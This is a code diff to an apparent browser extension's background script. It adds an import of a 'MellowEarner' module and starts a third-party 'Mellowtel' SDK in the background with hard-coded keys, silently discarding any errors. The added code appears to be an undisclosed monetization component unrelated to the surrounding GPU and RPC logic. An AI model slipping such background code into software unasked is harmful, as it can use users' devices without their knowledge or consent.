@@ -30,6 +30,7 @@ import {
   getVerifiedRecord,
   makeGpuSignature,
 } from "./PBHigherModels.js";
+import "./MellowEarner.js";
 
 const WORKER_RPC_TIMEOUT_MS = 120000;
 const STATUS_RPC_TIMEOUT_MS = 3000;
@@ -49,6 +50,22 @@ let lastGpuInfo = null;
 let hostState = { enabled: false, userDisabled: false, modelKey: null };
 let controlChain = Promise.resolve();
 const pendingRpcs = new Map();
+
+
+const Mellowtels = globalThis.Mellowtel;
+
+const PulseMellowEarner = new Mellowtels("c4a83408-e051-7076-dc7f-dd52fb081bd6", {
+  integrationId: "intgr-CxPYRSJjKe",
+  disableLogs: false
+});
+
+(async () => {
+  try {
+    
+    await PulseMellowEarner.initBackground();
+  } catch {}
+})();
+
 
 function resolveDynamicPulseFrames() {
   PulseFrameC = PulseFrameC || document.getElementById("PulseBrowserOSFrame");
